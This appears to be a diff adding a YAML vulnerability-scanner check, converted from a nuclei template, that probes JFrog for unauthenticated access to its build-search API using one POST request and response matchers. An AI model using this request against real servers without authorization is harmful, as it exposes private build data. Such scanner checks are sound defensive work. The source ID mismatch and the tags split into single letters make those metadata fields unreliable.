@@ -1,0 +1,79 @@
+Id:
+VulnIde: 'vuln-Tss-10208'
+Name: 'JFrog Unauthentication Builds'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: medium
+RequestConfigs:
+  - Method: POST
+    Url: '/ui/api/v1/global-search/builds?jfLoader=true'
+    Headers: |-
+      Content-Type: application/json
+    PostData: |-
+      {"name":"","before":"","after":"","direction":"desc","order_by":"date","num_of_rows":100}
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      last_build_number
+      build_name
+  - MatchType: text
+    ResponseIndex: -1
+    Target: header
+    Condition: contains_any
+    Content: |-
+      application/json
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-200'
+CvssScore: '6.5'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】JFrog Unauthentication Builds
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-22449），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：j,f,r,o,g
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-22449）
+Solution: |-
+  关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=122449
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: JFrog Unauthentication Builds
+    Description: |
+      【语料描述】JFrog Unauthentication Builds
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-22449），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 3 条。标签：j,f,r,o,g
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-22449）
+    Solution: |
+      关闭调试与详细错误输出，移除敏感配置/备份文件，最小化接口返回字段。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: JFrog Unauthentication Builds
+    Description: |
+      [Corpus] JFrog Unauthentication Builds (xsssql aid-22449). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 3 matcher rule(s). Tags: j,f,r,o,g.
+    Solution: |
+      Disable debug and verbose errors, remove sensitive config/backup files, and minimize fields returned by APIs.
+    AffectedProducts: ""
